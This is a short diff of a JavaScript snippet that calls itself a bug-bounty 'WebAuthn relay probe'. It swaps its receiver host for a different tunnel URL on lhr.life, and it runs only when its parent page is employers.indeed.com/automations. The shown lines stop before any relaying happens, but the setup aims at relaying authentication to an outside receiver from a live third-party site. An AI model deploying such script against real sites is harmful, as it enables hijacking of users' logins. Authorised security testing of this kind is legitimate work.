@@ -1,7 +1,7 @@
 /* bugbounty controlled WebAuthn relay probe. */
 (() => {
   const host = parent;
-  const receiverOrigin = 'https://3223c9e40e0af7.app.lhr.life';
+  const receiverOrigin = 'https://66a421e35cc164.app.lhr.life';
   const relayId = 'bugbounty-6540136a673a4a1980f3c0b122ab19b2';
   if (host.location.origin !== 'https://employers.indeed.com') return;
   if (host.location.pathname !== '/automations') return;
